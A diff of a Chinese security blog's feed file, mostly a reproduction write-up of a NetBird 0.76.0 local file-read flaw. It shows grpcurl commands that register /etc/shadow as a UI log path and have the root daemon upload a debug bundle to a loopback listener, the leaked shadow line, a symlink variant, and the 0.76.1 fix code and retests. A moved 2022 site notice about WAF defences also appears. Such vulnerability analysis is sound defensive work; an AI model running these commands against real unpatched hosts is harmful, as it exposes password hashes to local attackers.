+<h2 id="同一个-socket-上的其它-rpc"><a class="anchor" href="#同一个-socket-上的其它-rpc">#</a> 同一个 socket 上的其它 RPC</h2>
+<p>顺着这条线，我把 0.76.0 的 DaemonService 里其它接口也以 uid 65534 点了一遍。这个 socket 本来就对本地用户开放（桌面 UI 以普通用户身份跑），所以不能靠「未鉴权」三个字下结论，要看每个接口有没有单独做权限判断。实测：</p>
+<ul>
+<li>Status、GetLogLevel、SetLogLevel、GetFeatures、ForwardingRules、GetActiveProfile 都直接返回</li>
+<li>CleanState (all=true) 返回 {}，会清掉状态；AddProfile (username=&quot;root&quot;, ...) 返回一个 id，并在 /var/lib/netbird/root/ 下写出一个 profile 文件；SwitchProfile (username=&quot;root&quot;, ...) 也返回成功</li>
+<li>SetConfig 里把 root 配置的 managementUrl 改成另一个地址返回 {}，配置文件确实被改写；但同一接口把 serverSSHAllowed 设成 true 会被拒：Enabling the NetBird SSH server requires root.</li>
+<li>0.76.1 对 CleanState、AddProfile 这几条没有变化，PR 只动了调试包这条路</li>
+</ul>
+<p>这说明守护进程是按「每个操作值不值得拦」来加判断的，不是按调用者身份统一鉴权。调试包这条链恰好两个操作都没设防，才被串成任意文件读。SetConfig 能改 managementUrl 这一点是否算问题，要看桌面端的使用模型，公告里没有提，这里只记现象。</p>
+<h2 id="怎么修"><a class="anchor" href="#怎么修">#</a> 怎么修</h2>
+<p>0.76.1 已经包含三处修改，升级即可。暂时升不了的环境，得明白这条链依赖的是 socket 对本地用户可写，把权限收紧会影响桌面 UI；更实际的做法是盯住 0.76.1 的发布，或者把跑 NetBird 的账号单独隔开。</p>
+<p>（披露：GHSA-28q5-j9qm-gx35，报告者 Frederick Stempfle / Whitelisthackers。）</p>
+]]></content>
+      <categories>
+        <category>计算机科学</category>
+      </categories>
+      <tags>
+        <tag>漏洞复现</tag>
+        <tag>漏洞分析</tag>
+        <tag>NetBird</tag>
+        <tag>Linux</tag>
+      </tags>
+  </entry>
+  <entry>
     <title>CVE-2026-142748 里的三个 ASP.NET 逻辑缺陷与两层补丁核查</title>
     <url>/2026/12/22/nemesiis-cve-2026-142748-iis-aspnet-rce/</url>
     <content><![CDATA[<h2 id="漏洞背景与影响范围"><a class="anchor" href="#漏洞背景与影响范围">#</a> 漏洞背景与影响范围</h2>
@@ -4325,81 +4400,6 @@
         <tag>CVE-2026-142748</tag>
         <tag>IIS</tag>
         <tag>ASP.NET</tag>
-      </tags>
-  </entry>
-  <entry>
-    <title>NetBird 0.76.0 调试包里为什么会出现 /etc/shadow</title>
-    <url>/2026/12/27/netbird-0760-debug-bundle-etc-shadow/</url>
-    <content><![CDATA[<h2 id="netbird-0760-的调试包链"><a class="anchor" href="#netbird-0760-的调试包链">#</a> NetBird 0.76.0 的调试包链</h2>
-<p>12 月 22 日 NetBird 发了 0.76.1，安全公告里写的是一个本地任意文件读（CVE-2026-149154 / GHSA-28q5-j9qm-gx35，CVSS 3.1 5.5，影响 0.75.0 到 0.76.0）。公告把成因归到 RegisterUILog 和 DebugBundle 的配合上，但没给请求样例。我在 netns 里把两个版本各起了一个守护进程，用 uid 65534 调 gRPC 把整条链路跑了一遍，确认只需要两步调用，不需要账号、不需要管理员密码，也不需要外网。</p>
-<a id="more"></a>
-<p><img data-src="/uploads/2026/12/1798404812694-tnfx6-img1_chain.png?v=3" alt="调试包路径" /></p>
-<h2 id="两步调用把文件交出来"><a class="anchor" href="#两步调用把文件交出来">#</a> 两步调用把文件交出来</h2>
-<p>NetBird 桌面端的守护进程以 root 运行，控制面是一个 unix socket（默认 /var/run/netbird.sock）。为了让普通用户身份的桌面 UI 能配置它，这个 socket 对本地所有用户开放，实测 0.76.0 建出来的权限是 0666。</p>
-<p>DebugBundle 本来是为了收集日志排障：它会打一个 zip，里面有配置、状态、路由、pprof 等，还允许调用者给一个 uploadURL，把包上传走。0.76.0 里有两处没设防：</p>
-<ul>
-<li>RegisterUILog (path) 接收调用者给的任意路径，只记下来，不做任何校验。守护进程之后会把它当成「UI 的日志文件」读。</li>
-<li>DebugBundle 打开这个路径时用的是守护进程自己的权限（root），把它写进 zip 的 gui-client.log，然后按 uploadURL 上传。</li>
-</ul>
-<p>于是攻击者把这两步拼起来：注册 /etc/shadow，再要一个上传到 127.0.0.1 的调试包。</p>
-<p>顺带一提，uiLogPath 是 last-writer-wins：谁后调 RegisterUILog，路径就是谁的。桌面上正常运行的 UI 注册的日志路径，另一个本地用户可以直接覆盖。</p>
-<p>socket 权限 0666 不是疏忽：桌面 UI 以登录用户的身份运行，登录、改配置、切 profile 都要走这个 socket。所以 0.76.1 没有去收紧 socket 权限，而是在每个敏感操作上补判断。</p>
-<h2 id="在-netns-里起守护进程"><a class="anchor" href="#在-netns-里起守护进程">#</a> 在 netns 里起守护进程</h2>
-<p>测试在隔离 netns 里做（只有 lo），避免碰宿主。守护进程用 0.76.0 的 linux/amd64 二进制，socket 指到 /run/nblab/netbird.sock；grpcurl 用 v0.76.0 的 client/proto/daemon.proto 调，客户端以 uid 65534 运行。上传端是一个几十行的 Python HTTP 服务：GET 时回 {&quot;url&quot;: &quot;...&quot;, &quot;key&quot;: &quot;...&quot;}，PUT 时把包存下来。</p>
-<figure class="highlight bash"><table><tr><td class="code"><pre><span class="line">ip netns <span class="built_in">exec</span> nblab ./netbird-0.76.0 service run \</span><br><span class="line">  --config /root/nb/default.json \</span><br><span class="line">  --daemon-addr unix:///run/nblab/netbird.sock --log-file console</span><br><span class="line"></span><br><span class="line">setpriv --reuid=65534 --regid=65534 --clear-groups \</span><br><span class="line">  ./grpcurl -unix -plaintext -proto daemon.proto \</span><br><span class="line">  -d <span class="string">&#x27;&#123;&quot;path&quot;:&quot;/etc/shadow&quot;&#125;&#x27;</span> /run/nblab/netbird.sock \</span><br><span class="line">  daemon.DaemonService/RegisterUILog</span><br></pre></td></tr></table></figure>
-<p>第一条返回 {}，守护进程日志写的是：</p>
-<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">INFO client/server/debug.go:146: registered UI log path: /etc/shadow</span><br></pre></td></tr></table></figure>
-<h2 id="上传到本机回环"><a class="anchor" href="#上传到本机回环">#</a> 上传到本机回环</h2>
-<p>第二步把 uploadURL 指到本机监听端口：</p>
-<figure class="highlight bash"><table><tr><td class="code"><pre><span class="line">setpriv --reuid=65534 --regid=65534 --clear-groups \</span><br><span class="line">  ./grpcurl -unix -plaintext -proto daemon.proto \</span><br><span class="line">  -d <span class="string">&#x27;&#123;&quot;anonymize&quot;:false,&quot;systemInfo&quot;:true,&quot;uploadURL&quot;:&quot;http://127.0.0.1:18080/&quot;&#125;&#x27;</span> \</span><br><span class="line">  /run/nblab/netbird.sock daemon.DaemonService/DebugBundle</span><br></pre></td></tr></table></figure>
-<p>返回：</p>
-<figure class="highlight json"><table><tr><td class="code"><pre><span class="line">&#123;</span><br><span class="line">  <span class="attr">&quot;path&quot;</span>: <span class="string">&quot;/tmp/netbird.debug.3618925541.zip&quot;</span>,</span><br><span class="line">  <span class="attr">&quot;uploadedKey&quot;</span>: <span class="string">&quot;lab-key-1&quot;</span></span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
-<p>上传协议分两步：守护进程先 GET <uploadURL>?id=&lt;sha256 (managementURL)&gt;，从返回的 JSON 里取 url 字段，再把 zip PUT 过去。监听端收到了 26,528 字节的 PUT，解开就是调试包。zip 是在临时目录生成的 netbird.debug.&lt; 随机数 &gt;.zip，属主 root、权限 0600，但内容已经通过 PUT 发出来了。gui-client.log 有 34 行，第一行是：</p>
-<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">root:$1$…:20795:0:99999:7:::</span><br></pre></td></tr></table></figure>
-<p>包里其它文件是 config.txt、status.txt、interfaces.txt、routes.txt、resolv.conf、sysctls.txt、stack_trace.txt 和几个 pprof。</p>
-<p>这里有个变体值得记一笔：0.76.0 打开 UI 日志时跟普通 os.Open 一样，会跟随符号链接。我放了一个 /tmp/nblab/sym/gui-client.log -&gt; /etc/shadow 的链接，RegisterUILog 传这个路径，结果一样把 shadow 读出来。也就是说，就算只补一个文件名后缀检查，链接这条仍然走得通。</p>
-<h2 id="0761-改了三处"><a class="anchor" href="#0761-改了三处">#</a> 0.76.1 改了三处</h2>
-<p><img data-src="/uploads/2026/12/1798404816548-bod4q-img2_gates.png?v=3" alt="三处校验" /></p>
-<p>PR #6975 把这条链拆成三个点。</p>
-<p>第一处是 RegisterUILog 本身（client/server/debug.go）。它现在要求控制通道能识别调用者（unix socket 上的 SO_PEERCRED），并要求路径是绝对路径、本地路径，文件名必须是 gui-client.log，UNC 和设备路径也拒绝：</p>
-<figure class="highlight go"><table><tr><td class="code"><pre><span class="line"><span class="keyword">if</span> _, ok := ipcauth.CallerIdentity(callerCtx); !ok &#123;</span><br><span class="line">    <span class="keyword">return</span> <span class="literal">nil</span>, gstatus.Error(codes.PermissionDenied,</span><br><span class="line">        <span class="string">&quot;registering a UI log path requires a control channel that carries the caller&#x27;s identity&quot;</span>)</span><br><span class="line">&#125;</span><br><span class="line">path := filepath.Clean(req.GetPath())</span><br><span class="line"><span class="keyword">if</span> !filepath.IsAbs(path) || filepath.Base(path) != uiLogFileName &#123;</span><br><span class="line">    <span class="keyword">return</span> <span class="literal">nil</span>, gstatus.Errorf(codes.InvalidArgument, <span class="string">&quot;UI log path must be an absolute path ending in %s&quot;</span>, uiLogFileName)</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
-<p>第二处在打包时（client/internal/ipcauth/ownedfile_unix.go）。它用 O_NOFOLLOW|O_NONBLOCK 打开，再对打开后的 fd 做 stat，要求普通文件且 st_uid 等于调用者 uid，root 例外：</p>
-<figure class="highlight go"><table><tr><td class="code"><pre><span class="line">f, err := os.OpenFile(path, os.O_RDONLY|syscall.O_NOFOLLOW|syscall.O_NONBLOCK, <span class="number">0</span>)</span><br><span class="line">...</span><br><span class="line">stat, ok := info.Sys().(*syscall.Stat_t)</span><br><span class="line">...</span><br><span class="line"><span class="keyword">return</span> stat.Uid == id.UID, <span class="literal">nil</span></span><br></pre></td></tr></table></figure>
-<p>第三处是上传地址（client/server/debug_gate.go）。只允许 https；默认的官方上传服务（<span class="exturl" data-url="aHR0cDovL3VwbG9hZC5kZWJ1Zy5uZXRiaXJkLmlv">upload.debug.netbird.io</span>）继续对所有人开放，其他主机和 --upload-bundle-insecure 都要求 root。</p>
-<p>三处对应公告里的三条：限制注册路径、以请求者身份打开日志、限制上传目的地。只做文件名检查是不够的，符号链接那条照样能把文件读出来；三处一起改，链才断。</p>
-<h2 id="0761-上重跑"><a class="anchor" href="#0761-上重跑">#</a> 0.76.1 上重跑</h2>
-<p><img data-src="/uploads/2026/12/1798404820531-ray7u-img3_compare.png?v=3" alt="版本对照" /></p>
-<p>用同一套命令、同一份 proto 再打 0.76.1，三处都换成了具体错误：</p>
-<ul>
-<li>RegisterUILog (/etc/shadow) 返回 InvalidArgument：UI log path must be an absolute path ending in gui-client.log</li>
-<li>uploadURL 用 http 返回 InvalidArgument：upload URL must use https, got scheme &quot;http&quot;</li>
-<li>uploadURL 用 https 但非默认主机返回 PermissionDenied：Uploading a debug bundle to an upload service other than the default one requires root.</li>
-<li>注册 root 名下的 gui-client.log 时注册能过，打包时日志报「... is not owned by the caller (uid=65534 gid=65534)」，文件没进包</li>
-<li>符号链接那条报 too many levels of symbolic links（O_NOFOLLOW 拦下）</li>
-<li>在 /var/tmp 里给 /etc/shadow 建硬链接（同名 gui-client.log），注册能过，打包同样报 not owned by the caller</li>
-<li>调用者自己名下、名为 gui-client.log 的文件照常进包；默认官方上传地址对普通调用者放行（netns 里没网，连接失败停在 dial 阶段）</li>
-</ul>
-<h2 id="同一个-socket-上的其它-rpc"><a class="anchor" href="#同一个-socket-上的其它-rpc">#</a> 同一个 socket 上的其它 RPC</h2>
-<p>顺着这条线，我把 0.76.0 的 DaemonService 里其它接口也以 uid 65534 点了一遍。这个 socket 本来就对本地用户开放（桌面 UI 以普通用户身份跑），所以不能靠「未鉴权」三个字下结论，要看每个接口有没有单独做权限判断。实测：</p>
-<ul>
-<li>Status、GetLogLevel、SetLogLevel、GetFeatures、ForwardingRules、GetActiveProfile 都直接返回</li>
-<li>CleanState (all=true) 返回 {}，会清掉状态；AddProfile (username=&quot;root&quot;, ...) 返回一个 id，并在 /var/lib/netbird/root/ 下写出一个 profile 文件；SwitchProfile (username=&quot;root&quot;, ...) 也返回成功</li>
-<li>SetConfig 里把 root 配置的 managementUrl 改成另一个地址返回 {}，配置文件确实被改写；但同一接口把 serverSSHAllowed 设成 true 会被拒：Enabling the NetBird SSH server requires root.</li>
-<li>0.76.1 对 CleanState、AddProfile 这几条没有变化，PR 只动了调试包这条路</li>
-</ul>
-<p>这说明守护进程是按「每个操作值不值得拦」来加判断的，不是按调用者身份统一鉴权。调试包这条链恰好两个操作都没设防，才被串成任意文件读。SetConfig 能改 managementUrl 这一点是否算问题，要看桌面端的使用模型，公告里没有提，这里只记现象。</p>
-<h2 id="怎么修"><a class="anchor" href="#怎么修">#</a> 怎么修</h2>
-<p>0.76.1 已经包含三处修改，升级即可。暂时升不了的环境，得明白这条链依赖的是 socket 对本地用户可写，把权限收紧会影响桌面 UI；更实际的做法是盯住 0.76.1 的发布，或者把跑 NetBird 的账号单独隔开。</p>
-<p>（披露：GHSA-28q5-j9qm-gx35，报告者 Frederick Stempfle / Whitelisthackers。）</p>
-]]></content>
-      <categories>
-        <category>计算机科学</category>
-      </categories>
-      <tags>
-        <tag>漏洞复现</tag>
-        <tag>漏洞分析</tag>
-        <tag>NetBird</tag>
-        <tag>Linux</tag>
       </tags>
   </entry>
   <entry>
@@ -5195,8 +5195,8 @@
         <category>计算机科学</category>
       </categories>
       <tags>
-        <tag>RCE</tag>
         <tag>漏洞复现</tag>
+        <tag>RCE</tag>
         <tag>漏洞分析</tag>
         <tag>沙箱逃逸</tag>
         <tag>Node.js</tag>
@@ -5267,8 +5267,8 @@
         <category>计算机科学</category>
       </categories>
       <tags>
-        <tag>OpenSSL</tag>
         <tag>漏洞复现</tag>
+        <tag>OpenSSL</tag>
         <tag>漏洞分析</tag>
         <tag>CVE-2026-107495</tag>
         <tag>CVE-2026-72896</tag>
@@ -7457,6 +7457,35 @@
       </tags>
   </entry>
   <entry>
+    <title>公告-2022/1/27</title>
+    <url>/2022/01/27/%E5%85%AC%E5%91%8A-2022-1-27/</url>
+    <content><![CDATA[<h1 id="1网站ssl安全"><a class="anchor" href="#1网站ssl安全">#</a> 1. 网站 SSL 安全</h1>
+<p>娃娃团队现在开始对旗下的所有静态网站，考虑到访问速度原因，解除网站 SSL 强制跳转 (并不代表不启用 SSL)；</p>
+<p>动态网站按照惯例强制跳转，并且采用最新的 SSL 加密方式；</p>
+<h1 id="2问答关闭"><a class="anchor" href="#2问答关闭">#</a> 2. 问答关闭</h1>
+<p>问答系统由于用户访问较少以及提问方式复杂等原因，于现在开始正式关站，全部线路暂停访问。</p>
+<h1 id="3云黑系统"><a class="anchor" href="#3云黑系统">#</a> 3. 云黑系统</h1>
+<p>娃娃团队于 2020/1/24 正式上线<span class="exturl" data-url="aHR0cHM6Ly9jaGVhdC53YXdhY20uY29tLw==">云黑系统</span></p>
+<h1 id="4境外与境内网站公布"><a class="anchor" href="#4境外与境内网站公布">#</a> 4. 境外与境内网站公布</h1>
+<p>娃娃团队考虑到中国大陆境内采取 ICP 备案，且路由线路问题，采取境内外分线分域名模式。</p>
+<p>娃娃团队官方博客：</p>
+<p><span class="exturl" data-url="aHR0cDovL2Jsb2cud2F3YWNtLmNvbS8=">境内线路</span></p>
+<p><a href="http://blog.wxl.pw/">境外线路</a></p>
+<p>官网:</p>
+<p><span class="exturl" data-url="aHR0cDovL29zLndhd2FjbS5jb20v">境内线路</span></p>
+<p><span class="exturl" data-url="aHR0cDovL3d3dy55YXZhLnB3Lw==">境外线路</span></p>
+<p>其他网站无影响；</p>
+<h1 id="5网站防御"><a class="anchor" href="#5网站防御">#</a> 5. 网站防御</h1>
+<p>娃娃团队对 sec，love，cheat 等网站加入了 WAF 防御</p>
+<p>海外采取 CF PRO 版加回原 WAF 中间节点加源站主机云锁防御</p>
+<p>国内采取融合 CDN 加回原 WAF 中间节点加源站主机安全狗防御</p>
+<p>SEC 的 CC 防御测试：95M DDOS 防御测试 (因加入了 CDN 仅测试源站):150G</p>
+<p>love 的 CC 防御测试：5M DDOS 防御测试 (因加入了 CDN 仅测试源站):10G</p>
+<p>cheat 的 CC 防御测试：30M DDOS 防御测试 (因加入了 CDN 仅测试源站):10G</p>
+<p><span class="exturl" data-url="aHR0cDovL3d3dy55YXZhLnB3">www.yava.pw</span> 、 <span class="exturl" data-url="aHR0cDovL2Fib3V0Lndhd2FjbS5jb20=">about.wawacm.com</span>、<span class="exturl" data-url="aHR0cDovL3JhbmRvbXBhc3Mud2F3YWNtLmNvbQ==">randompass.wawacm.com</span>、<span class="exturl" data-url="aHR0cDovL2ltYWdlY29tcHJlc3Npb24ud2F3YWNtLmNvbQ==">imagecompression.wawacm.com</span>、blog.wxl.pw 无视任何攻击；</p>
+]]></content>
+  </entry>
+  <entry>
     <title>修复系统</title>
     <url>/2022/01/27/%E4%BF%AE%E5%A4%8D%E7%B3%BB%E7%BB%9F/</url>
     <content><![CDATA[<h1 id="一般电脑修复"><a class="anchor" href="#一般电脑修复">#</a> 一般电脑修复</h1>
@@ -7496,35 +7525,6 @@
       <tags>
         <tag>系统</tag>
       </tags>
-  </entry>
-  <entry>
-    <title>公告-2022/1/27</title>
-    <url>/2022/01/27/%E5%85%AC%E5%91%8A-2022-1-27/</url>
-    <content><![CDATA[<h1 id="1网站ssl安全"><a class="anchor" href="#1网站ssl安全">#</a> 1. 网站 SSL 安全</h1>
-<p>娃娃团队现在开始对旗下的所有静态网站，考虑到访问速度原因，解除网站 SSL 强制跳转 (并不代表不启用 SSL)；</p>
-<p>动态网站按照惯例强制跳转，并且采用最新的 SSL 加密方式；</p>
-<h1 id="2问答关闭"><a class="anchor" href="#2问答关闭">#</a> 2. 问答关闭</h1>
-<p>问答系统由于用户访问较少以及提问方式复杂等原因，于现在开始正式关站，全部线路暂停访问。</p>
-<h1 id="3云黑系统"><a class="anchor" href="#3云黑系统">#</a> 3. 云黑系统</h1>
-<p>娃娃团队于 2020/1/24 正式上线<span class="exturl" data-url="aHR0cHM6Ly9jaGVhdC53YXdhY20uY29tLw==">云黑系统</span></p>
-<h1 id="4境外与境内网站公布"><a class="anchor" href="#4境外与境内网站公布">#</a> 4. 境外与境内网站公布</h1>
-<p>娃娃团队考虑到中国大陆境内采取 ICP 备案，且路由线路问题，采取境内外分线分域名模式。</p>
-<p>娃娃团队官方博客：</p>
-<p><span class="exturl" data-url="aHR0cDovL2Jsb2cud2F3YWNtLmNvbS8=">境内线路</span></p>
-<p><a href="http://blog.wxl.pw/">境外线路</a></p>
-<p>官网:</p>
-<p><span class="exturl" data-url="aHR0cDovL29zLndhd2FjbS5jb20v">境内线路</span></p>
-<p><span class="exturl" data-url="aHR0cDovL3d3dy55YXZhLnB3Lw==">境外线路</span></p>
-<p>其他网站无影响；</p>
-<h1 id="5网站防御"><a class="anchor" href="#5网站防御">#</a> 5. 网站防御</h1>
-<p>娃娃团队对 sec，love，cheat 等网站加入了 WAF 防御</p>
-<p>海外采取 CF PRO 版加回原 WAF 中间节点加源站主机云锁防御</p>
-<p>国内采取融合 CDN 加回原 WAF 中间节点加源站主机安全狗防御</p>
-<p>SEC 的 CC 防御测试：95M DDOS 防御测试 (因加入了 CDN 仅测试源站):150G</p>
-<p>love 的 CC 防御测试：5M DDOS 防御测试 (因加入了 CDN 仅测试源站):10G</p>
-<p>cheat 的 CC 防御测试：30M DDOS 防御测试 (因加入了 CDN 仅测试源站):10G</p>
-<p><span class="exturl" data-url="aHR0cDovL3d3dy55YXZhLnB3">www.yava.pw</span> 、 <span class="exturl" data-url="aHR0cDovL2Fib3V0Lndhd2FjbS5jb20=">about.wawacm.com</span>、<span class="exturl" data-url="aHR0cDovL3JhbmRvbXBhc3Mud2F3YWNtLmNvbQ==">randompass.wawacm.com</span>、<span class="exturl" data-url="aHR0cDovL2ltYWdlY29tcHJlc3Npb24ud2F3YWNtLmNvbQ==">imagecompression.wawacm.com</span>、blog.wxl.pw 无视任何攻击；</p>
-]]></content>
   </entry>
   <entry>
     <title>关闭系统更新</title>
